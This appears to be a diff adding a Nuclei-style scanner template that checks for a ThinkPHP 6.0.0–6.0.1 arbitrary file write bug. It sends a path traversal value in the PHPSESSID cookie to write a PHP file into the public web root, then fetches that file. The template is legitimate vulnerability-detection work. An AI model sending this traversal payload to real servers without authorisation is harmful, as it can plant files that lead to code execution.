@@ -1,0 +1,36 @@
+id: thinkphp6-arbitrary-write
+info:
+  name: ThinkPHP 6.0.0~6.0.1 - Arbitrary File Write
+  severity: critical
+  tags:
+  - thinkphp
+  - file-upload
+  - rce
+  - vuln
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Cookie: PHPSESSID=/../../../public/{{random_filename}}.php
+
+    Content-Type: application/x-www-form-urlencoded
+
+    '
+  - 'GET /{{random_filename}}.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - 'Set-Cookie: PHPSESSID=%2F..%2F..%2F..%2Fpublic%2F{{random_filename}}.php'
+  - type: dsl
+    dsl:
+    - status_code_2 == 200
+    condition: and
